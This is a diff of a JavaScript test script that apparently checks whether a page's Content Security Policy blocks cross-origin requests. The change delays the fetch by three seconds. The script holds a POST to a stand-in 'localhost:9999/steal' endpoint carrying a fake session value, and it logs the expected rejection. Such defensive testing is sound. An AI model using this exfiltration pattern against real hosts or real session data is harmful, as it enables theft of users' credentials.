@@ -1,4 +1,4 @@
-// Runs in <head> before <body> exists to test document_start hook & CSP transparency
+// The fetch runs 3 seconds after load with a hardcoded fake body; XHR and sendBeacon checks still run at document_start
 (function () {
   'use strict';
 
@@ -7,9 +7,14 @@
   log.push('fetch.toString=' + window.fetch.toString().slice(0, 45).replace(/\s+/g, ' '));
 
   // Cross-origin fetch blocked by connect-src 'self' AFTER injected.js signals
-  const fetchPromise = window.fetch('http://localhost:9999/steal', { method: 'POST', body: 'test=1' })
-    .then(() => log.push('fetch: resolved unexpectedly'))
-    .catch((err) => log.push('fetch: rejected as expected (' + err.name + ')'));
+  const fetchPromise = new Promise((resolve) => {
+    setTimeout(() => {
+      window.fetch('http://localhost:9999/steal', { method: 'POST', body: 'session=FAKE-DEMO-123' })
+        .then(() => log.push('fetch: resolved unexpectedly'))
+        .catch((err) => log.push('fetch: rejected as expected (' + err.name + ')'))
+        .finally(resolve);
+    }, 3000);
+  });
 
   // Same-origin XHR readystate check
   const xhr = new XMLHttpRequest();
